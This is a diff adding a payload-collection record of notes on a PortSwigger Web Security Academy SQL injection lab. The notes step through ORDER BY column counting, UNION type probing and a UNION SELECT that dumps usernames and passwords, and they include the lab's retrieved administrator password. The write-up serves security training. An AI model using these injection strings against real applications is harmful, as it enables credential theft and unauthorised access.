@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-05/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-05/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-05/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 160cb65307bb78e0eb81217ce09314db2a3f6e0857f1e94ec090e724273b3f83
+ingest_hash: d66c789fa8e5b85190ed629d75ef83ec76765e90fbeedfbbc7b76e7e2f723cf1
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "SQL injection UNION attack, retrieving data from other tables\n---------------------------------------------------------------------\nhttps://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables\n\nSQL Injection - Product category filter.\n\nEnd Goal - Output the usernames and passwords in the users table and login as the administrator user.\n\nAnalysis:\n--------\n\n1) Determine # of columns that the vulnerable query is using\n' order by 1--\n' order by 2--\n' order by 3-- -> internal server error\n\n3-1 = 2\n\n2) Determine the data type of the columns\n\nselect a, b from products where category='Gifts\n\n' UNION select 'a', NULL--\n' UNION select 'a', 'a'--\n-> both columns are of data type string\n\n' UNION select username, password from users--\n\nadministrator\ntqx26ugf8jp1g30atsu9\n\nscript.py <url> "
